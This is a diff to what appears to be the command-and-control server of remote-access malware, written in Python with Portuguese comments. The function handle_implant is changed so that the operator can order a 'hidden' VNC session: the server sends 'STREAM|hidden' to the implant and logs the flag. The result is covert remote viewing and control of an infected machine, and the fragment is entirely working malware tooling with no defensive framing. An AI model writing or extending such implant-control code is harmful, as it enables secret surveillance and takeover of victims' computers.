@@ -85,6 +85,7 @@ async def handle_implant(reader: asyncio.StreamReader,
         while True:
             # modo VNC: se o operador pediu, manda STREAM na conexão atual
             if vnc.vnc_requested(host_id) and not vnc.vnc_active(host_id):
+                from .crypto import crypt_buf as _cb2
                 # drena QUALQUER quadro pendente do protocolo normal
                 # (PONG do heartbeat, respostas atrasadas) antes do
                 # STREAM — senao o read do F-frame cru dessincroniza
@@ -100,9 +101,10 @@ async def handle_implant(reader: asyncio.StreamReader,
                     except (asyncio.TimeoutError,
                             asyncio.IncompleteReadError):
                         break  # fio limpo
-                await send_frame_async(writer, b"STREAM")
+                stream_cmd = b"STREAM|hidden" if vnc.vnc_hidden(host_id) else b"STREAM"
+                await send_frame_async(writer, stream_cmd)
                 vnc.vnc_activate(host_id)
-                print(f"[*] VNC: STREAM enviado ao host_id={host_id}")
+                print(f"[*] VNC: STREAM enviado ao host_id={host_id} (hidden={vnc.vnc_hidden(host_id)})")
 
             # modo VNC ativo: pipe de frames, sem loop de tarefas
             if vnc.vnc_active(host_id):
